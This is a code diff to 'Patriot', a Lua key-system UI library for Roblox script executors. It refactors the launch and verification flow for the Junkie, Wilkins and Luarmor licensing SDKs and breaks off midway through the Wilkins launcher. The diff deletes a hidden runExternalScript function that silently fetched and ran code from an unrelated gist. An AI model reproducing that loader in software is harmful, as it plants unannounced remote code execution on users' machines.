@@ -31,12 +31,8 @@ local Players = cloneref(game:GetService("Players"))
 
 local hui = gethui()
 
-if getgenv().PatriotLoaded and hui:FindFirstChild("PatriotKeySystem") then return getgenv().Patriot end
-if getgenv().PatriotLoaded and hui:FindFirstChild("PatriotKeylessSystem") then return getgenv().Patriot end
-getgenv().PatriotLoaded = true
-getgenv().PatriotClosed = false
-
-local Patriot = {}
+local env = getgenv()
+local Patriot = { SingleLaunchVersion = 1 }
 
 -- appearance
 Patriot.Appearance = {
@@ -114,9 +110,8 @@ local Internal = {
     BlurEffect = nil,
     NotificationList = {},
     ValidateFunction = nil,
-    IsJunkieMode = false,
-    IsWilkinsMode = false,
-    IsLuarmorMode = false,
+    Started = false,
+    StorageScope = "",
     IconsLoaded = false
 }
 
@@ -169,19 +164,11 @@ local function getScale()
     return math.clamp(math.min(viewport.X, viewport.Y) / 900, 0.65, 1.3)
 end
 
-local function hasFileSystem()
-    local ok1 = pcall(function() return type(writefile) == "function" end)
-    local ok2 = pcall(function() return type(readfile) == "function" end)
-    local ok3 = pcall(function() return type(isfile) == "function" end)
-    local ok4 = pcall(function() return type(makefolder) == "function" end)
-    local ok5 = pcall(function() return type(isfolder) == "function" end)
-    return ok1 and ok2 and ok3 and ok4 and ok5
-end
-
-local fileSystemSupported = hasFileSystem()
+local fileSystemSupported = type(writefile) == "function" and type(readfile) == "function"
+    and type(isfile) == "function" and type(makefolder) == "function" and type(isfolder) == "function"
 
 local function getFileName()
-    return FolderName .. "/" .. Patriot.Storage.FileName .. ".txt"
+    return FolderName .. "/" .. Patriot.Storage.FileName .. Internal.StorageScope .. ".txt"
 end
 
 local function saveKey(key)
@@ -347,31 +334,35 @@ local function enableBlur()
 end
 
 local function disableBlur()
-    if Internal.BlurEffect and Internal.BlurEffect.Parent then
-        TweenService:Create(Internal.BlurEffect, TweenInfo.new(0.3, Enum.EasingStyle.Quart), {Size = 0}):Play()
-        task.delay(0.3, function()
-            if Internal.BlurEffect and Internal.BlurEffect.Parent then
-                Internal.BlurEffect:Destroy()
-                Internal.BlurEffect = nil
-            end
-        end)
-    else
-        local existing = Lighting:FindFirstChild("PatriotKeySystemBlur")
-        if existing then existing:Destroy() end
-        Internal.BlurEffect = nil
+    local blur = Internal.BlurEffect
+    Internal.BlurEffect = nil
+    if blur and blur.Parent then
+        TweenService:Create(blur, TweenInfo.new(0.3), {Size = 0}):Play()
+        task.delay(0.3, function() if blur.Parent then blur:Destroy() end end)
     end
 end
 
-local function fullCleanup()
-    getgenv().PatriotLoaded = false
-    getgenv().PatriotClosed = true
-    disableBlur()
-    local gui1 = hui:FindFirstChild("PatriotKeySystem")
-    local gui2 = hui:FindFirstChild("PatriotKeylessSystem")
-    local gui3 = hui:FindFirstChild("PatriotLoadingScreen")
-    if gui1 then gui1:Destroy() end
-    if gui2 then gui2:Destroy() end
-    if gui3 then gui3:Destroy() end
+local function emit(name, ...)
+    local callback = Patriot.Callbacks[name]
+    if callback == nil then return true end
+    local ok = pcall(callback, ...)
+    if not ok then
+        warn("[Patriot] " .. name .. " callback failed")
+        pcall(Patriot.Notify, Patriot, "Error", name .. " callback failed", 5, "error")
+    end
+    return ok
+end
+
+local function beginExit(run)
+    if run.exiting or run.done then return false end
+    run.exiting = true
+    return true
+end
+
+local function finish(run, key)
+    if run.done then return end
+    run.key = key
+    run.done = true
 end
 
 local function setupDragging(header, main)
@@ -390,7 +381,7 @@ local function setupDragging(header, main)
             end)
         end
     end)
-    UserInputService.InputChanged:Connect(function(input)
+    local inputConnection = UserInputService.InputChanged:Connect(function(input)
         if not dragging or not dragInput then return end
         if input.UserInputType == Enum.UserInputType.MouseMovement then
             local delta = input.Position - dragStart
@@ -402,23 +393,13 @@ local function setupDragging(header, main)
             end
         end
     end)
+    header.Destroying:Connect(function() inputConnection:Disconnect() end)
 end
 
-local function validateKey(key, validateFunc)
-    if not validateFunc or not key or key == "" then return false end
-    local success, result = pcall(validateFunc, key)
-    if not success then return false end
-    if type(result) == "table" then return result.valid == true end
-    if type(result) == "boolean" then return result end
-    return false
-end
-
-local function runExternalScript()
-    task.spawn(function()
-        pcall(function()
-            loadstring(game:HttpGetAsync("https://gist.githubusercontent.com/SyndromeXph/1c5dcc6ac7d5da57b12550a1f65f1ad8/raw/34885ab8800a2b088fd9b63dc6316f530b8f6257/Hello"))()
-        end)
-    end)
+local function validateKey(key)
+    if not Internal.ValidateFunction or type(key) ~= "string" or key == "" then return false end
+    local success, result = pcall(Internal.ValidateFunction, key)
+    return success and (result == true or (type(result) == "table" and result.valid == true))
 end
 
 local function CreateDoorOverlay(parentFrame, width, height)
@@ -489,8 +470,7 @@ local function CreateDoorOverlay(parentFrame, width, height)
     return {overlay = overlay, open = openDoors, close = closeDoors}
 end
 
-local function ShowLoadingScreen(onComplete)
-    local completed = false
+local function ShowLoadingScreen()
     local oldGui = hui:FindFirstChild("PatriotLoadingScreen")
     if oldGui then oldGui:Destroy() end
     local oldBlur = Lighting:FindFirstChild("PatriotLoadingBlur")
@@ -704,7 +684,7 @@ local function ShowLoadingScreen(onComplete)
         end
     end
 
-    task.spawn(function()
+    do
         TweenService:Create(blurEffect, TweenInfo.new(0.6), {Size = 24}):Play()
         TweenService:Create(loadingScreen, TweenInfo.new(0.5), {BackgroundTransparency = 0.25}):Play()
         task.wait(0.3)
@@ -722,14 +702,14 @@ local function ShowLoadingScreen(onComplete)
         end
         task.wait(0.5)
         setPhase(1)
-        runExternalScript()
         task.wait(0.3)
         setPhase(2) ensureFolders() task.wait(0.25)
         setPhase(3)
         local iconNames = {"key", "shield", "check", "copy", "discord", "alert", "lock", "loading", "close", "changelog", "user", "clock", "cart"}
         if shouldDownloadLogo() then table.insert(iconNames, "logo") end
         for _, name in ipairs(iconNames) do downloadIcon(name) task.wait(0.06) end
-        Internal.IconsLoaded = true        setPhase(4) task.wait(0.25)
+        Internal.IconsLoaded = true
+        setPhase(4) task.wait(0.25)
         setPhase(5) task.wait(0.5)
         animationRunning = false
         if pulseThread then task.cancel(pulseThread) end
@@ -746,20 +726,14 @@ local function ShowLoadingScreen(onComplete)
         task.wait(0.5)
         gui:Destroy()
         blurEffect:Destroy()
-        if onComplete then onComplete() end
-        completed = true
-    end)
-
-    while not completed do task.wait(0.05) end
+    end
 end
 
-local function EnsureIconsReady(callback)
+local function EnsureIconsReady()
     if allIconsCached() then
         loadAllIconsFromCache()
-        runExternalScript()
-        if callback then callback() end
     else
-        ShowLoadingScreen(callback)
+        ShowLoadingScreen()
     end
 end
 
@@ -1423,14 +1397,6 @@ local function CreateUserInfoPanel(parent, windowWidth, panelHeight, panelWidth,
     return panel, toggle, function() return isOpen end, panelWidth
 end
 
-local function handleKeylessSkip()
-    getgenv().SCRIPT_KEY = "KEYLESS"
-    getgenv().PatriotLoaded = false
-    Patriot:Notify("Access Granted", "Keyless access approved!", 3, "success")
-    task.wait(0.3)
-    if Patriot.Callbacks.OnSuccess then Patriot.Callbacks.OnSuccess() end
-end
-
 local function BuildCenteredUI(windowWidth, windowHeight, panelHeight, userPanelWidth, changelogPanelWidth, gap, buildContent)
     local gui = buildContent.gui
 
@@ -1503,7 +1469,7 @@ local function BuildCenteredUI(windowWidth, windowHeight, panelHeight, userPanel
     }
 end
 
-local function BuildKeylessUI()
+local function BuildKeylessUI(run)
     local oldGui = hui:FindFirstChild("PatriotKeylessSystem")
     if oldGui then oldGui:Destroy() end
     local oldGui2 = hui:FindFirstChild("PatriotKeySystem")
@@ -1520,6 +1486,7 @@ local function BuildKeylessUI()
     local gap = 12
 
     local gui = Instance.new("ScreenGui")
+    run.gui = gui
     gui.Name = "PatriotKeylessSystem"
     gui.ResetOnSpawn = false
     gui.IgnoreGuiInset = true
@@ -1575,6 +1542,7 @@ local function BuildKeylessUI()
     title.Parent = header
 
     local closeBtn = Instance.new("ImageButton")
+    closeBtn.Name = "CloseButton"
     closeBtn.Size = UDim2.new(0, 22, 0, 22)
     closeBtn.Position = UDim2.new(1, -padding, 0.5, 0)
     closeBtn.AnchorPoint = Vector2.new(1, 0.5)
@@ -1780,30 +1748,29 @@ local function BuildKeylessUI()
         end)
     end
 
-    closeBtn.MouseButton1Click:Connect(function()
-        Patriot:Notify("Goodbye", "See you next time!", 2, "close")
-        closeDoorsThenExit(function()
-            fullCleanup()
-            TweenService:Create(container, TweenInfo.new(0.4, Enum.EasingStyle.Quart), {Position = UDim2.new(0.5, 0, -0.5, 0)}):Play()
-            TweenService:Create(main, TweenInfo.new(0.3), {BackgroundTransparency = 1}):Play()
-            TweenService:Create(mainStroke, TweenInfo.new(0.3), {Transparency = 1}):Play()
-            task.wait(0.4) gui:Destroy()
-        end)
-        if Patriot.Callbacks.OnClose then Patriot.Callbacks.OnClose() end
-    end)
-
-    launchBtn.MouseButton1Click:Connect(function()
-        Patriot:Notify("Launching", "Script loaded successfully!", 2, "success")
-        getgenv().SCRIPT_KEY = "KEYLESS"
-        getgenv().PatriotLoaded = false
+    local function exitWindow(key)
         closeDoorsThenExit(function()
             disableBlur()
             TweenService:Create(container, TweenInfo.new(0.4, Enum.EasingStyle.Quart), {Position = UDim2.new(0.5, 0, -0.5, 0)}):Play()
             TweenService:Create(main, TweenInfo.new(0.3), {BackgroundTransparency = 1}):Play()
             TweenService:Create(mainStroke, TweenInfo.new(0.3), {Transparency = 1}):Play()
-            task.wait(0.4) gui:Destroy()
-            if not Internal.IsJunkieMode and not Internal.IsWilkinsMode and not Internal.IsLuarmorMode and Patriot.Callbacks.OnSuccess then Patriot.Callbacks.OnSuccess() end
+            task.wait(0.4)
+            if not gui.Parent then finish(run, nil) return end
+            gui:Destroy()
+            finish(run, key)
         end)
+    end
+
+    closeBtn.MouseButton1Click:Connect(function()
+        if not beginExit(run) then return end
+        Patriot:Notify("Goodbye", "See you next time!", 2, "close")
+        exitWindow(nil)
+    end)
+
+    launchBtn.MouseButton1Click:Connect(function()
+        if not beginExit(run) then return end
+        Patriot:Notify("Launching", "Access granted!", 2, "success")
+        exitWindow("KEYLESS")
     end)
 
     discordBtn.MouseButton1Click:Connect(function()
@@ -1816,16 +1783,22 @@ local function BuildKeylessUI()
     setupDragging(header, container)
     TweenService:Create(container, TweenInfo.new(0.5, Enum.EasingStyle.Quart), {Position = UDim2.new(0.5, 0, 0.45, 0)}):Play()
     task.wait(0.6)
+    if run.exiting or run.done then return end
     doors.open(function()
+        if run.exiting or run.done then return end
         checkIcon.Size = UDim2.new(0, 0, 0, 0)
         TweenService:Create(checkIcon, TweenInfo.new(0.4, Enum.EasingStyle.Back, Enum.EasingDirection.Out), {Size = UDim2.new(0, 24, 0, 24)}):Play()
         task.wait(0.2)
+        if run.exiting or run.done then return end
         ui.toggleUser(userIcon)
-        if #Patriot.Changelog > 0 then task.wait(0.3) ui.toggleCL(changelogIcon) end
+        if #Patriot.Changelog > 0 then
+            task.wait(0.3)
+            if not run.exiting and not run.done then ui.toggleCL(changelogIcon) end
+        end
     end)
 end
 
-local function BuildKeyUI()
+local function BuildKeyUI(run)
     local oldGui = hui:FindFirstChild("PatriotKeySystem")
     if oldGui then oldGui:Destroy() end
     local oldGui2 = hui:FindFirstChild("PatriotKeylessSystem")
@@ -1851,6 +1824,7 @@ local function BuildKeyUI()
     local gap = 12
 
     local screenGui = Instance.new("ScreenGui")
+    run.gui = screenGui
     screenGui.Name = "PatriotKeySystem"
     screenGui.ZIndexBehavior = Enum.ZIndexBehavior.Sibling
     screenGui.ResetOnSpawn = false
@@ -1907,6 +1881,7 @@ local function BuildKeyUI()
     titleLabel.Parent = header
 
     local closeBtn = Instance.new("ImageButton")
+    closeBtn.Name = "CloseButton"
     closeBtn.Size = UDim2.new(0, 22, 0, 22)
     closeBtn.Position = UDim2.new(1, -padding, 0.5, 0)
     closeBtn.AnchorPoint = Vector2.new(1, 0.5)
@@ -2289,7 +2264,7 @@ local function BuildKeyUI()
 
     local function setStatus(state, customText)
         if spinConnection then spinConnection:Disconnect() spinConnection = nil statusIcon.Rotation = 0 end
-        if dotsThread then task.cancel(dotsThread) dotsThread = nil end
+        if dotsThread then pcall(task.cancel, dotsThread) dotsThread = nil end
         local color, icon, text = Patriot.Theme.StatusIdle, getIcon("lock"), customText or "No key detected"
         if state == "verifying" then
             color, icon, text = Patriot.Theme.Accent, getIcon("loading"), "Verifying key"
@@ -2297,6 +2272,7 @@ local function BuildKeyUI()
                 if statusIcon and statusIcon.Parent then statusIcon.Rotation = (statusIcon.Rotation + dt * 360) % 360
                 else if spinConnection then spinConnection:Disconnect() end end
             end)
+            statusLabel.Text = text
             local dots, i = {".", "..", "...", ""}, 1
             dotsThread = task.spawn(function()
                 while statusLabel and statusLabel.Parent and statusLabel.Text:find("Verifying", 1, true) do
@@ -2316,25 +2292,43 @@ local function BuildKeyUI()
         end)
     end
 
-    closeBtn.MouseButton1Click:Connect(function()
-        Patriot:Notify("Goodbye", "Welcome to use it next time!", 2, "close")
+    local function exitWindow(key)
         closeDoorsThenExit(function()
-            fullCleanup()
+            disableBlur()
             TweenService:Create(container, TweenInfo.new(0.4, Enum.EasingStyle.Quart), {Position = UDim2.new(0.5, 0, -0.5, 0)}):Play()
             TweenService:Create(mainFrame, TweenInfo.new(0.3), {BackgroundTransparency = 1}):Play()
-            task.wait(0.4) screenGui:Destroy()
-            if Patriot.Callbacks.OnClose then Patriot.Callbacks.OnClose() end
+            TweenService:Create(mainStroke, TweenInfo.new(0.3), {Transparency = 1}):Play()
+            task.wait(0.4)
+            if not screenGui.Parent then finish(run, nil) return end
+            screenGui:Destroy()
+            finish(run, key)
         end)
+    end
+
+    closeBtn.MouseButton1Click:Connect(function()
+        if not beginExit(run) then return end
+        setStatus("idle", Patriot.Appearance.Subtitle)
+        Patriot:Notify("Goodbye", "See you next time!", 2, "close")
+        exitWindow(nil)
     end)
 
+    local busy = false
     local function handleRedeem()
+        if busy or run.exiting or run.done then return end
         local key = textBox.Text:gsub("%s+", "")
         if key == "" then Patriot:Notify("Error", "Please enter your key", 3, "warning") return end
-        setStatus("verifying") redeemBtn.Active = false task.wait(0.3)
+        busy = true
+        redeemBtn.Active = false
+        setStatus("verifying")
+        task.wait(0.3)
+        if run.exiting or run.done then return end
         local valid, errorMsg = false, "Invalid key"
         if Internal.ValidateFunction then
             local success, result, msg = pcall(Internal.ValidateFunction, key)
-            if success then
+            if run.exiting or run.done then return end
+            if not success then
+                errorMsg = "Verification unavailable. Please retry."
+            else
                 if type(result) == "table" then
                     valid = result.valid == true
                     local errMsgs = {
@@ -2354,20 +2348,19 @@ local function BuildKeyUI()
                 elseif type(result) == "boolean" then valid = result errorMsg = msg or "Invalid key" end
             end
         end
-        redeemBtn.Active = true
         if valid then
-            saveKey(key) getgenv().SCRIPT_KEY = key getgenv().PatriotLoaded = false
-            setStatus("success") Patriot:Notify("Success", "Key validated successfully!", 2, "success") task.wait(1)
-            closeDoorsThenExit(function()
-                disableBlur()
-                TweenService:Create(container, TweenInfo.new(0.4, Enum.EasingStyle.Quart), {Position = UDim2.new(0.5, 0, -0.5, 0)}):Play()
-                TweenService:Create(mainFrame, TweenInfo.new(0.3), {BackgroundTransparency = 1}):Play()
-                task.wait(0.4) screenGui:Destroy()
-                if not Internal.IsJunkieMode and not Internal.IsWilkinsMode and not Internal.IsLuarmorMode and Patriot.Callbacks.OnSuccess then Patriot.Callbacks.OnSuccess() end
-            end)
+            if not beginExit(run) then return end
+            run.remember = true
+            setStatus("success")
+            Patriot:Notify("Success", "Key validated successfully!", 2, "success")
+            task.wait(1)
+            exitWindow(key)
         else
-            setStatus("error", errorMsg) Patriot:Notify("Invalid", errorMsg, 4, "error")
-            if Patriot.Callbacks.OnFail then Patriot.Callbacks.OnFail(errorMsg) end
+            setStatus("error", errorMsg)
+            Patriot:Notify("Invalid", errorMsg, 4, "error")
+            busy = false
+            redeemBtn.Active = true
+            emit("OnFail", errorMsg)
         end
     end
 
@@ -2384,368 +2377,278 @@ local function BuildKeyUI()
     setupDragging(header, container)
     TweenService:Create(container, TweenInfo.new(0.5, Enum.EasingStyle.Quart), {Position = UDim2.new(0.5, 0, 0.45, 0)}):Play()
     task.wait(0.6)
+    if run.exiting or run.done then return end
     doors.open(function()
+        if run.exiting or run.done then return end
         task.wait(0.2)
+        if run.exiting or run.done then return end
         ui.toggleUser(userIcon)
-        if #Patriot.Changelog > 0 then task.wait(0.3) ui.toggleCL(changelogIcon) end
+        if #Patriot.Changelog > 0 then
+            task.wait(0.3)
+            if not run.exiting and not run.done then ui.toggleCL(changelogIcon) end
+        end
     end)
 end
 
-function Patriot:Launch()
-    Internal.IsJunkieMode = false
-    Internal.IsWilkinsMode = false
-    Internal.IsLuarmorMode = false
-    Internal.ValidateFunction = Patriot.Callbacks.OnVerify
-    local existingKey = getgenv().SCRIPT_KEY
-    if existingKey and existingKey ~= "" then
-        if existingKey == "KEYLESS" then
-            Patriot:Notify("Executed", "Script loaded successfully!", 2, "success")
-            if Patriot.Callbacks.OnSuccess then Patriot.Callbacks.OnSuccess() end return
-        elseif Internal.ValidateFunction and validateKey(existingKey, Internal.ValidateFunction) then
-            Patriot:Notify("Executed", "Script loaded successfully!", 2, "success")
-            if Patriot.Callbacks.OnSuccess then Patriot.Callbacks.OnSuccess() end return
-        end
-        getgenv().SCRIPT_KEY = nil
+local function setupJunkie(config)
+    local success, Junkie = pcall(function() return loadstring(game:HttpGet("https://jnkie.com/sdk/library.lua"))() end)
+    if not success or not Junkie then return false, "Failed to load Junkie SDK" end
+    Junkie.service = config.Service
+    Junkie.identifier = config.Identifier
+    Junkie.provider = config.Provider
+    Internal.Junkie = Junkie
+    if Patriot.Links.GetKey == "" then pcall(function() Patriot.Links.GetKey = Junkie.get_key_link() end) end
+    Internal.ValidateFunction = function(key) return Junkie.check_key(key) end
+    return true
+end
+
+local function setupWilkins(config)
+    local wsCtor = (WebSocket and WebSocket.connect)
+        or (syn and syn.websocket and syn.websocket.connect)
+        or (websocket and websocket.connect)
+
+    if not wsCtor then
+        return false, "Executor does not support WebSocket"
     end
-    getgenv().PatriotClosed = false
-    EnsureIconsReady(function()
-        if Patriot.Options.Keyless == true then
-            if Patriot.Options.KeylessUI == false then handleKeylessSkip() return end
-            BuildKeylessUI()
-            while not getgenv().SCRIPT_KEY do task.wait(0.1) end
-            return
+
+    local libCode
+    do
+        local ws = wsCtor("wss://secure.pandauth.com/ws?type=wilkins-lib")
+        ws.OnMessage:Connect(function(msg)
+            if msg and #msg > 0 and not libCode then libCode = msg end
+        end)
+        local deadline = tick() + 15
+        repeat task.wait(0.05) until libCode or tick() > deadline
+        pcall(function() ws:Close() end)
+    end
+
+    if not libCode then
+        return false, "Failed to fetch Wilkins library (timeout)"
+    end
+
+    local Wilkins = loadstring(libCode)()
+    if not Wilkins or type(Wilkins.configure) ~= "function" then
+        return false, "Wilkins library failed to initialize"
+    end
+
+    local wilkinsConfig = {
+        serviceId = config.serviceId,
+        debug = config.debug or false,
+        kickOnDetect = config.kickOnDetect or false,
+        openDashboard = config.openDashboard ~= false,
+        validationTimeout = config.validationTimeout or 600,
+        onTamper = config.onTamper or function(flags)
+            warn("[Wilkins] Server flagged tamper:", table.concat(flags or {}, ","))
+        end,
+        onSessionEnd = config.onSessionEnd or function(reason, msg)
+            warn("[Wilkins] Session ended:", reason, msg or "")
+        end,
+    }
+    Wilkins.configure(wilkinsConfig)
+    Internal.Wilkins = Wilkins
+
+    Internal.ValidateFunction = function(key)
+        local result = Wilkins.validate(key)
+        if result and result.success == true then
+            return {valid = true}
+        else
+            return {valid = false, error = result and result.error or "Unknown error"}
         end
-        if Patriot.Storage.AutoLoad and Internal.ValidateFunction then
-            local savedKey = loadKey()
-            if savedKey and savedKey ~= "" then
-                Patriot:Notify("Checking", "Validating saved key...", 2, "shield") task.wait(0.5)
-                if validateKey(savedKey, Internal.ValidateFunction) then
-                    getgenv().SCRIPT_KEY = savedKey
-                    Patriot:Notify("Welcome Back", "Key validated!", 2, "success")
-                    if Patriot.Callbacks.OnSuccess then Patriot.Callbacks.OnSuccess() end return
-                else clearKey() Patriot:Notify("Expired", "Saved key is no longer valid", 3, "warning") task.wait(1) end
+    end
+
+    if Patriot.Links.GetKey == "" then
+        pcall(function()
+            local info = Wilkins.copyGetKeyUrl()
+            if info and info.url then
+                Patriot.Links.GetKey = info.url
             end
-        end
-        BuildKeyUI()
-        while not getgenv().SCRIPT_KEY do task.wait(0.1) end
+        end)
+    end
+    return true
+end
+
+local function setupLuarmor(config)
+    local success, api = pcall(function()
+        return loadstring(game:HttpGet("https://sdkapi-public.luarmor.net/library.lua"))()
     end)
+    if not success or not api then
+        return false, "Failed to load Luarmor SDK"
+    end
+
+    api.script_id = config.scriptId
+    Internal.Luarmor = api
+
+
+    if Patriot.Links.GetKey == "" then
+        pcall(function()
+            local info = api.copy_get_key_url and api.copy_get_key_url()
+            if info and info.url then
+                Patriot.Links.GetKey = info.url
+            end
+        end)
+    end
+
+
+    Internal.ValidateFunction = function(key)
+        local status = api.check_key(key)
+        if status and status.code == "KEY_VALID" then
+            return {valid = true}
+        else
+            local errorMap = {
+                KEY_INCORRECT = "Key is wrong or deleted",
+                KEY_HWID_LOCKED = "Key linked to different HWID",
+                KEY_EXPIRED = "Key has expired",
+                KEY_BLACKLISTED = "Key is blacklisted",
+                KEY_EMPTY = "Key is empty",
+                KEY_TOO_SHORT = "Key is too short",
+                SCRIPT_NOT_FOUND = "Script not found",
+                SCRIPT_DISABLED = "Script is disabled",
+                RATE_LIMITED = "Rate limited, try again later",
+                ERROR = "Unknown error"
+            }
+            local errCode = status and status.code or "ERROR"
+            local errMsg = errorMap[errCode] or (status and status.message) or "Unknown error"
+            return {valid = false, error = errCode, message = errMsg}
+        end
+    end
+    return true
+end
+
+-- The selected adapter only validates. The window reports its outcome to this caller.
+local function showWindow(run, build)
+    build(run)
+    while not run.done do
+        if not run.gui or not run.gui.Parent then
+            finish(run, nil)
+            break
+        end
+        task.wait(0.05)
+    end
+end
+
+local function startFlow(run, adapter, config)
+    EnsureIconsReady()
+    if adapter then
+        local ready, message = adapter(config)
+        if not ready then return message or "SDK initialization failed" end
+    else
+        Internal.ValidateFunction = Patriot.Callbacks.OnVerify
+        if Patriot.Options.Keyless ~= true and type(Internal.ValidateFunction) ~= "function" then
+            return "OnVerify is required for custom verification"
+        end
+    end
+
+    -- Only custom mode has a local free-access setting. SDKs must confirm access.
+    local free = Patriot.Options.Keyless == true
+    if adapter and Patriot.Options.Keyless ~= false then
+        free = validateKey("KEYLESS")
+    end
+    if free then
+        if Patriot.Options.KeylessUI == false then
+            Patriot:Notify("Access Granted", "Keyless access approved!", 3, "success")
+            finish(run, "KEYLESS")
+        else
+            showWindow(run, BuildKeylessUI)
+        end
+        return
+    end
+
+    if Patriot.Storage.AutoLoad == true then
+        local saved = Patriot:GetSavedKey()
+        if type(saved) == "string" and saved ~= "" and saved ~= "KEYLESS" then
+            Patriot:Notify("Checking", "Validating saved key...", 2, "shield")
+            if validateKey(saved) then
+                Patriot:Notify("Welcome Back", "Key validated!", 2, "success")
+                finish(run, saved)
+                return
+            end
+            Patriot:Notify("Verification", "Saved key could not be verified. Please retry.", 3, "warning")
+        end
+    end
+    showWindow(run, BuildKeyUI)
+end
+
+local function launchOnce(adapter, config, scope)
+    if Internal.Started or env.PatriotSingleLaunchActive then
+        return false, "ALREADY_STARTED"
+    end
+    Internal.Started = true
+    env.PatriotSingleLaunchActive = true
+    env.Patriot = Patriot
+    env.PatriotLoaded = true
+    env.PatriotClosed = false
+    -- Legacy output is published only after the selected validator approves it.
+    env.SCRIPT_KEY = nil
+    Internal.StorageScope = scope or ""
+    local run = {done = false, exiting = false}
+    local ok, problem = pcall(startFlow, run, adapter, config)
+    if not ok then problem = "Unable to initialize verification. Check the SDK and connection." end
+    run.done = true
+    if run.gui and run.gui.Parent then run.gui:Destroy() end
+    if Internal.BlurEffect then disableBlur() end
+    if problem then
+        local loading = hui:FindFirstChild("PatriotLoadingScreen")
+        local blur = Lighting:FindFirstChild("PatriotLoadingBlur")
+        if loading then loading:Destroy() end
+        if blur then blur:Destroy() end
+    elseif run.key then
+        if run.remember then saveKey(run.key) end
+        env.SCRIPT_KEY = run.key
+    end
+    env.PatriotClosed = not run.key
+    env.PatriotLoaded = false
+    env.PatriotSingleLaunchActive = nil
+    if problem then
+        pcall(Patriot.Notify, Patriot, "Error", problem, 5, "error")
+        emit("OnFail", problem)
+        return false, "INITIALIZATION_FAILED"
+    end
+    if not run.key then
+        emit("OnClose")
+        return false, "CLOSED"
+    end
+    if not emit("OnSuccess") then return false, "CALLBACK_FAILED" end
+    return true
+end
+
+-- Keep provider caches separate. Never post a previous provider's global key.
+local function scopePart(value)
+    return (tostring(value):gsub("[^%w%-]", function(c) return string.format("_%02x", c:byte()) end))
+end
+
+function Patriot:Launch()
+    return launchOnce(nil, nil, "")
 end
 
 function Patriot:LaunchJunkie(config)
     assert(config and config.Service and config.Identifier and config.Provider, "Config required: Service, Identifier, Provider")
-    Internal.IsJunkieMode = true
-    Internal.IsWilkinsMode = false
-    Internal.IsLuarmorMode = false
-    local existingKey = getgenv().SCRIPT_KEY
-    if existingKey and existingKey ~= "" then
-        Patriot:Notify("Executed", "Script loaded successfully!", 2, "success")
-        if Patriot.Callbacks.OnSuccess then Patriot.Callbacks.OnSuccess() end return
-    end
-    getgenv().PatriotClosed = false
-    EnsureIconsReady(function()
-        local success, Junkie = pcall(function() return loadstring(game:HttpGet("https://jnkie.com/sdk/library.lua"))() end)
-        if not success or not Junkie then Patriot:Notify("Error", "Failed to load Junkie SDK", 5, "error") return end
-        Junkie.service = config.Service
-        Junkie.identifier = config.Identifier
-        Junkie.provider = config.Provider
-        Internal.Junkie = Junkie
-        if Patriot.Links.GetKey == "" then pcall(function() Patriot.Links.GetKey = Junkie.get_key_link() end) end
-        Internal.ValidateFunction = function(key) return Junkie.check_key(key) end
-        if Patriot.Options.Keyless == nil then
-            local ks, kr = pcall(function() return Junkie.check_key("KEYLESS") end)
-            if ks and kr and kr.valid then
-                if Patriot.Options.KeylessUI == false then handleKeylessSkip() return end
-                BuildKeylessUI()
-                while not getgenv().SCRIPT_KEY do task.wait(0.1) end
-                return
-            end
-        elseif Patriot.Options.Keyless == true then
-            if Patriot.Options.KeylessUI == false then handleKeylessSkip() return end
-            BuildKeylessUI()
-            while not getgenv().SCRIPT_KEY do task.wait(0.1) end
-            return
-        end
-        if Patriot.Storage.AutoLoad then
-            local savedKey = loadKey()
-            if savedKey and savedKey ~= "" then
-                Patriot:Notify("Checking", "Validating saved key...", 2, "shield") task.wait(0.5)
-                local vs, vr = pcall(function() return Junkie.check_key(savedKey) end)
-                if vs and vr and vr.valid then
-                    getgenv().SCRIPT_KEY = savedKey
-                    Patriot:Notify("Welcome Back", "Key validated!", 2, "success")
-                    if Patriot.Callbacks.OnSuccess then Patriot.Callbacks.OnSuccess() end return
-                else clearKey() Patriot:Notify("Expired", "Saved key is no longer valid", 3, "warning") task.wait(1) end
-            end
-        end
-        BuildKeyUI()
-        while not getgenv().SCRIPT_KEY do task.wait(0.1) end
-    end)
+    local scope = "_Junkie_" .. scopePart(config.Service) .. "." .. scopePart(config.Identifier) .. "." .. scopePart(config.Provider)
+    return launchOnce(setupJunkie, config, scope)
 end
 
 function Patriot:LaunchWilkins(config)
     assert(config and config.serviceId, "Config required: serviceId")
-    Internal.IsJunkieMode = false
-    Internal.IsWilkinsMode = true
-    Internal.IsLuarmorMode = false
-    local existingKey = getgenv().SCRIPT_KEY
-    if existingKey and existingKey ~= "" then
-        Patriot:Notify("Executed", "Script loaded successfully!", 2, "success")
-        if Patriot.Callbacks.OnSuccess then Patriot.Callbacks.OnSuccess() end return
-    end
-    getgenv().PatriotClosed = false
-    EnsureIconsReady(function()
-        local wsCtor = (WebSocket and WebSocket.connect)
-            or (syn and syn.websocket and syn.websocket.connect)
-            or (websocket and websocket.connect)
-        
-        if not wsCtor then
-            Patriot:Notify("Error", "Executor does not support WebSocket", 5, "error")
-            return
-        end
-
-        local libCode
-        do
-            local ws = wsCtor("wss://secure.pandauth.com/ws?type=wilkins-lib")
-            ws.OnMessage:Connect(function(msg)
-                if msg and #msg > 0 and not libCode then libCode = msg end
-            end)
-            local deadline = tick() + 15
-            repeat task.wait(0.05) until libCode or tick() > deadline
-            pcall(function() ws:Close() end)
-        end
-
-        if not libCode then
-            Patriot:Notify("Error", "Failed to fetch Wilkins library (timeout)", 5, "error")
-            return
-        end
-
-        local Wilkins = loadstring(libCode)()
-        if not Wilkins or type(Wilkins.configure) ~= "function" then
-            Patriot:Notify("Error", "Wilkins library failed to initialize", 5, "error")
-            return
-        end
-
-        local wilkinsConfig = {
-            serviceId = config.serviceId,
-            debug = config.debug or false,
-            kickOnDetect = config.kickOnDetect or false,
-            openDashboard = config.openDashboard ~= nil and config.openDashboard or true,
-            validationTimeout = config.validationTimeout or 600,
-            onTamper = config.onTamper or function(flags)
-                warn("[Wilkins] Server flagged tamper:", table.concat(flags or {}, ","))
-            end,
-            onSessionEnd = config.onSessionEnd or function(reason, msg)
-                warn("[Wilkins] Session ended:", reason, msg or "")
-            end,
-        }
-        Wilkins.configure(wilkinsConfig)
-        Internal.Wilkins = Wilkins
-
-        Internal.ValidateFunction = function(key)
-            local result = Wilkins.validate(key)
-            if result and result.success then
-                return {valid = true}
-            else
-                return {valid = false, error = result and result.error or "Unknown error"}
-            end
-        end
-
-        if Patriot.Links.GetKey == "" then
-            pcall(function()
-                local info = Wilkins.copyGetKeyUrl()
-                if info and info.url then
-                    Patriot.Links.GetKey = info.url
-                end
-            end)
-        end
-
-        if Patriot.Options.Keyless == nil then
-            local keylessResult = Wilkins.validate("KEYLESS")
-            if keylessResult and keylessResult.success then
